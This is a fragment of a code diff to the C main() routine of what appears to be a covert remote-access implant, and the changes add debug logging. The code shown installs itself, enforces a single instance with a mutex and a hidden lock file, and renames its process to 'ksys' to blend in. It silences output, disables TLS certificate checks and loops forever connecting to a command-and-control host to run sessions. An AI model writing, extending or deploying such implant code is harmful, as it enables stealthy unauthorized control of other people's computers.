+            WSADATA w; WSAStartup(MAKEWORD(2,2), &w);
+#endif
+            rng_seed();
+            return selftest();
+        }
     }
-
 #ifdef _WIN32
     WSADATA w; WSAStartup(MAKEWORD(2,2), &w);
 #else
     signal(SIGPIPE, SIG_IGN);
 #endif
-
     if (install){ install_self(); return 0; }
 
 #ifdef _WIN32
     CreateMutexA(NULL, FALSE, "Global\\ksysb");
-    if (GetLastError() == ERROR_ALREADY_EXISTS) return 0;
+    if (GetLastError() == ERROR_ALREADY_EXISTS){ lg("already running"); return 0; }
 #else
     int lf = open("/tmp/.ksys.lock", O_CREAT|O_RDWR, 0600);
-    if (lf >= 0 && flock(lf, LOCK_EX|LOCK_NB)) return 0;
+    if (lf >= 0 && flock(lf, LOCK_EX|LOCK_NB)){ lg("already running"); return 0; }
   #ifdef __linux__
     prctl(PR_SET_NAME, "ksys", 0, 0, 0);
   #endif
@@ -872,22 +1016,21 @@ int main(int argc, char **argv){
         freopen("/dev/null","w",stderr);
     }
 #endif
-
     rng_seed();
 #ifdef USE_TLS
     SSL_library_init();
     tls_ctx = SSL_CTX_new(TLS_client_method());
     SSL_CTX_set_verify(tls_ctx, SSL_VERIFY_NONE, NULL);
 #endif
-
     for (;;){
+        lg("dial %s:%d", C2_HOST, C2_PORT);
         conn = dial(C2_HOST, C2_PORT, 8000);
         if (conn != BAD_SOCK){
             int one = 1;
             setsockopt(conn, SOL_SOCKET, SO_KEEPALIVE, (char *)&one, sizeof one);
             session();
             sock_close(conn);
-        }
+        } else lg("dial failed");
         sock_sleep(RECONNECT * 1000);
     }
     return 0;
